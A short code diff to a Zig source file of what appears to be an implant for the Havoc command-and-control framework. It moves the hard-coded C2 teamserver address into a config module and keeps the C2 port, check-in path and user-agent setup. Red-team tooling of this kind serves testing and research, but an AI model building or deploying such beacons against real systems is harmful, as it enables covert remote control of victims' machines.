@@ -1,5 +1,6 @@
 const std = @import("std");
 const common = @import("../common.zig");
+const config = @import("../config.zig");
 const resolver = @import("../resolver.zig");
 const defs = @import("../definitions/definitions.zig");
 const tasking = @import("../core/tasking.zig");
@@ -8,7 +9,7 @@ const havoc = @import("havoc.zig");
 const dbg = common.dbg;
 
 // C2 Configuration (Havoc Teamserver)
-const C2_HOST = std.unicode.utf8ToUtf16LeStringLiteral("172.29.49.190");
+const C2_HOST = config.c2_host_wide;
 const C2_PORT = 80;
 const C2_PATH = std.unicode.utf8ToUtf16LeStringLiteral("/api/v1/checkin");
 const USER_AGENT = u16_ua: {
